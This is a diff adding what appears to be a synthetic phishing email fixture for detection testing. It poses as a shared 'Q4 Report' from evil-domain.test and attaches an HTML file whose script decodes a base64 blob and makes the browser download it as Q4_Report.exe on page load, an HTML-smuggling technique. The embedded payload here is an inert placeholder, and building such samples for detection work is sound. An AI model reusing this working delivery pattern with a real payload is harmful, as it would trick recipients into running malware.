@@ -1,0 +1,49 @@
+Received: from relay.evil-domain.test (relay.evil-domain.test [198.51.100.45])
+    by mx.example.com with ESMTP id mno345;
+    Sat, 29 Nov 2026 14:00:00 +0000
+Authentication-Results: mx.example.com;
+    spf=pass smtp.mailfrom=evil-domain.test;
+    dkim=pass header.d=evil-domain.test;
+    dmarc=pass header.from=evil-domain.test
+Return-Path: <docs@evil-domain.test>
+From: "Document Share" <docs@evil-domain.test>
+To: target@example.com
+Subject: Shared Document: Q4 Report
+Date: Sat, 29 Nov 2026 14:00:00 +0000
+Message-ID: <synth-005@evil-domain.test>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="boundary-smuggle"
+
+--boundary-smuggle
+Content-Type: text/plain; charset="utf-8"
+
+A document has been shared with you. Please open the attached HTML file to view it.
+
+--boundary-smuggle
+Content-Type: text/html; name="Q4_Report_2026.html"
+Content-Disposition: attachment; filename="Q4_Report_2026.html"
+Content-Transfer-Encoding: 7bit
+
+<html>
+<head><title>Loading Document...</title></head>
+<body>
+<p>Loading your document, please wait...</p>
+<script>
+// Synthetic HTML smuggling pattern for detection testing
+var encodedData = "UEsDBBQAAAAIAHRoaXMgaXMgc3ludGhldGljIGRhdGE=";
+var decoded = atob(encodedData);
+var byteArray = new Uint8Array(decoded.length);
+for (var i = 0; i < decoded.length; i++) {
+    byteArray[i] = decoded.charCodeAt(i);
+}
+var blob = new Blob([byteArray], {type: "application/octet-stream"});
+var url = URL.createObjectURL(blob);
+var link = document.createElement("a");
+link.href = url;
+link.download = "Q4_Report.exe";
+link.click();
+</script>
+</body>
+</html>
+
+--boundary-smuggle--
